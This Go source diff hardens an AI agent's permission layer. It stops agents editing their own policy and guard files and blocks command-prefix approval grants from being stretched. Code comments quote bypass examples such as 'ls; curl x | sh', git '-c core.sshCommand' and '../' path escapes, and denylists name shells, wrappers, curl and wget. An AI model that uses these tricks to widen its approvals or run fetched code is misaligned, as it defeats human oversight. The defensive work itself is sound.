@@ -9,6 +9,9 @@ import (
 	"encoding/hex"
 	"encoding/json"
 	"fmt"
+	"path"
+	"path/filepath"
+	"regexp"
 	"strings"
 	"sync"
 	"time"
@@ -84,13 +87,44 @@ func SelfProtected(cwd, tool string, input map[string]any) bool {
 		return true
 	}
 	if fileEditTools[tool] {
+		cfg, cfgErr := userConfigDir()
 		for _, p := range editPaths(input) {
 			if insideGitMetadata(cwd, p) {
+				return true
+			}
+			// The bindings, agent policies and guard files, wherever this platform keeps them (the glob rule only
+			// knows the Linux default). Same normalisation as the globs: cleaned, case-insensitive, relative to cwd.
+			if cfgErr == nil && inConfigDir(filepath.Join(cfg, "share2us"), cwd, p) {
 				return true
 			}
 		}
 	}
 	return false
+}
+
+// inConfigDir: is p (absolute, or relative to cwd) the directory dir or inside it? Compared after resolving symlinks
+// (a project link into the config dir, a symlinked $HOME) and with the same normalisation as the globs.
+func inConfigDir(dir, cwd, p string) bool {
+	if !filepath.IsAbs(p) {
+		p = filepath.Join(cwd, p)
+	}
+	for _, d := range []string{dir, resolveForMatch(dir)} {
+		for _, f := range []string{p, resolveForMatch(p)} {
+			nd, nf := strings.ToLower(normalizeMatchPath(d)), strings.ToLower(normalizeMatchPath(f))
+			if nf == nd || strings.HasPrefix(nf, strings.TrimRight(nd, "/")+"/") {
+				return true
+			}
+		}
+	}
+	return false
+}
+
+// resolveForMatch resolves the symlinks of the longest existing prefix of p, or returns p when that fails.
+func resolveForMatch(p string) string {
+	if r, err := resolvedOrParent(p); err == nil {
+		return r
+	}
+	return p
 }
 
 type parkedApproval struct {
@@ -180,7 +214,7 @@ func (rt *Runtime) grantCovers(ctx context.Context, agentID, tool, text string) 
 			return true
 		case g.Scope == "command" && g.CommandHash == hash:
 			return true
-		case g.Scope == "command" && g.Pattern != "" && strings.HasPrefix(text, g.Pattern):
+		case g.Scope == "command" && g.Pattern != "" && grantPrefixCovers(tool, g.Pattern, text):
 			return true
 		}
 	}
@@ -410,4 +444,161 @@ func (rt *Runtime) setApprovalBridge(client AgentClient, runners map[string]Agen
 	s.mu.Lock()
 	defer s.mu.Unlock()
 	s.client, s.runners, s.deps = client, runners, deps
+}
+
+// grantPrefixCovers: does a command-prefix grant cover this action? A bare HasPrefix let the prefix `git` cover
+// `git -c core.sshCommand=... push`, `ls` cover `ls; curl x | sh` and `Edit /proj` cover `Edit /project2/x` or
+// `Edit /proj/../etc/x`. The prefix now has to end on a word (or directory) boundary, and what follows it may not
+// chain, pipe, redirect or expand another command.
+func grantPrefixCovers(tool, pattern, text string) bool {
+	if pattern == "" || !strings.HasPrefix(text, pattern) {
+		return false
+	}
+	// A grant already on file for a bare shell, interpreter, wrapper or git covers only that exact text.
+	if tool == "Bash" && BroadGrantPrefix(pattern) != "" {
+		return text == pattern
+	}
+	if tool != "Bash" {
+		pp, ok1 := strings.CutPrefix(pattern, tool+" ")
+		tp, ok2 := strings.CutPrefix(text, tool+" ")
+		if ok1 && ok2 {
+			pp = path.Clean(strings.ReplaceAll(strings.TrimSpace(pp), `\`, "/"))
+			tp = path.Clean(strings.ReplaceAll(strings.TrimSpace(tp), `\`, "/"))
+			return tp == pp || strings.HasPrefix(tp, strings.TrimRight(pp, "/")+"/")
+		}
+		return text == pattern
+	}
+	rest := text[len(pattern):]
+	if rest == "" {
+		return true
+	}
+	last := pattern[len(pattern)-1]
+	if last != ' ' && last != '\t' && last != '/' && rest[0] != ' ' && rest[0] != '\t' {
+		return false
+	}
+	if strings.ContainsAny(rest, "\n\r;&|`<>(") || strings.Contains(rest, "${") || strings.Contains(rest, "$[") {
+		return false
+	}
+	// `./scripts/../../tmp/evil.sh` starts with the granted directory and leaves it.
+	if dotDotSegment.MatchString(rest) {
+		return false
+	}
+	// git options whose value is a program to run, on any subcommand (`git fetch --upload-pack=...`).
+	if f := strings.Fields(pattern); len(f) > 0 && programName(f[0]) == "git" && gitProgramOption.MatchString(rest) {
+		return false
+	}
+	return true
+}
+
+var gitProgramOption = regexp.MustCompile(`(^|\s)(-c\S*|--config\S*|--upload-pack\S*|--receive-pack\S*|--exec\S*|--ext-diff|--textconv|--open-files-in-pager\S*|--git-dir\S*|--work-tree\S*|--exec-path\S*)($|[=\s])`)
+
+var dotDotSegment = regexp.MustCompile(`(^|[/\s"'=:])\.\.($|[/\s"':])`)
+
+// Programs a command-prefix grant may not name in a way that lets them run anything.
+var (
+	// wrappers run whatever command follows them: refused with any arguments.
+	broadWrapper = map[string]bool{
+		"env": true, "xargs": true, "sudo": true, "doas": true, "eval": true, "exec": true, "nohup": true, "time": true,
+		"timeout": true, "nice": true, "command": true, "builtin": true, "ssh": true, "watch": true, "setsid": true,
+		"find": true, "cmd": true, "powershell": true, "pwsh": true, "wsl": true, "start": true,
+		"flock": true, "strace": true, "ltrace": true, "script": true, "su": true, "runuser": true, "chroot": true, "unshare": true,
+		"nsenter": true, "tmux": true, "screen": true, "parallel": true, "stdbuf": true, "taskset": true, "ionice": true, "rlwrap": true,
+		"tar": true, "rsync": true, "osascript": true, "gdb": true, "lldb": true, "xvfb-run": true, "dbus-launch": true,
+	}
+	// interpreters and shells: refused bare or with a flag that takes the code to run (bash -c, node -e); a script or
+	// module argument (`bash scripts/deploy.sh`, `python3 -m pytest`) is a specific command and fine.
+	broadInterpreter = map[string]bool{
+		"sh": true, "bash": true, "zsh": true, "dash": true, "fish": true, "ksh": true, "csh": true, "tcsh": true,
+		"python": true, "python2": true, "python3": true, "node": true, "perl": true, "ruby": true, "php": true,
+		"lua": true, "deno": true, "bun": true, "npx": true, "pnpx": true, "java": true, "rscript": true, "tclsh": true,
+		"sqlite3": true, "psql": true, "mysql": true, "pwsh-preview": true,
+	}
+)
+
+// programName: the program a word names, lowercased, without its directory or a .exe.
+func programName(w string) string {
+	w = strings.ReplaceAll(w, `\`, "/")
+	return strings.TrimSuffix(strings.ToLower(path.Base(w)), ".exe")
+}
+
+// broadSubcommands: programs whose listed subcommands run arbitrary code or containers (`npm run <any script>`,
+// `go run ./x`, `docker run`). A bare program is refused too; any other subcommand (`npm test`, `docker ps`) is fine.
+var broadSubcommands = map[string]map[string]bool{
+	"npm":     {"run": true, "run-script": true, "exec": true, "x": true, "install": true, "i": true, "ci": true, "publish": true, "init": true},
+	"pnpm":    {"run": true, "exec": true, "dlx": true, "install": true, "add": true, "i": true},
+	"yarn":    {"run": true, "exec": true, "dlx": true, "install": true, "add": true, "global": true},
+	"go":      {"run": true, "generate": true, "install": true, "get": true},
+	"cargo":   {"run": true, "install": true, "script": true},
+	"docker":  {"run": true, "exec": true, "compose": true, "build": true, "cp": true},
+	"podman":  {"run": true, "exec": true, "build": true},
+	"kubectl": {"exec": true, "run": true, "apply": true, "cp": true, "debug": true, "port-forward": true},
+	"pip":     {"install": true, "download": true},
+	"pip3":    {"install": true, "download": true},
+	"gem":     {"install": true},
+	"make":    {},
+	"gradle":  {},
+	"mvn":     {},
+	"curl":    {},
+	"wget":    {},
+	"awk":     {},
+	"gawk":    {},
+	"busybox": {},
+}
+
+// BroadGrantPrefix returns a reason when a command prefix asked for in a consent request is too broad to grant
+// (empty when it is fine). It is a denylist, so it errs towards refusing: a bare shell, interpreter, wrapper, build
+// tool or `git`; a wrapper with any arguments; a shell or interpreter followed by any option (`bash -lc`, `node -pe`,
+// `node --eval=...`; only `python -m module` is let through); `git` with `-c`, `--config-env` or `--exec-path` before
+// its subcommand (they run programs named in their value). Name the exact command instead.
+func BroadGrantPrefix(prefix string) string {
+	words := strings.Fields(prefix)
+	for len(words) > 0 && strings.Contains(words[0], "=") && !strings.HasPrefix(words[0], "-") {
+		words = words[1:] // leading VAR=value assignments
+	}
+	if len(words) == 0 {
+		return ""
+	}
+	prog := programName(words[0])
+	why := func() string {
+		return "`" + strings.Join(words, " ") + "` would allow any command; name the whole command or script it should run, for example `bash scripts/deploy.sh` or `npm test`"
+	}
+	switch {
+	case broadWrapper[prog]:
+		return why()
+	case (prog == "npm" || prog == "pnpm" || prog == "yarn") && len(words) >= 3 && (words[1] == "run" || words[1] == "run-script") && !strings.HasPrefix(words[2], "-"):
+		// a named package script (`npm run lint`) is a specific command
+	case broadSubcommands[prog] != nil && (len(words) == 1 || broadSubcommands[prog][words[1]] || strings.HasPrefix(words[1], "-")):
+		if prog == "curl" || prog == "wget" || prog == "make" || prog == "gradle" || prog == "mvn" || prog == "awk" || prog == "gawk" || prog == "busybox" {
+			if len(words) == 1 {
+				return why()
+			}
+			break
+		}
+		return why()
+	case prog == "git":
+		if len(words) == 1 {
+			return why()
+		}
+		for i := 1; i < len(words); i++ {
+			w := words[i]
+			if w == "-C" {
+				i++
+				continue
+			}
+			if !strings.HasPrefix(w, "-") {
+				break
+			}
+			if strings.HasPrefix(w, "-c") || strings.HasPrefix(w, "--config") || strings.HasPrefix(w, "--exec-path") {
+				return why()
+			}
+		}
+	case broadInterpreter[prog]:
+		if len(words) == 1 {
+			return why()
+		}
+		if strings.HasPrefix(words[1], "-") && !(strings.HasPrefix(prog, "python") && words[1] == "-m" && len(words) > 2) {
+			return why()
+		}
+	}
+	return ""
 }
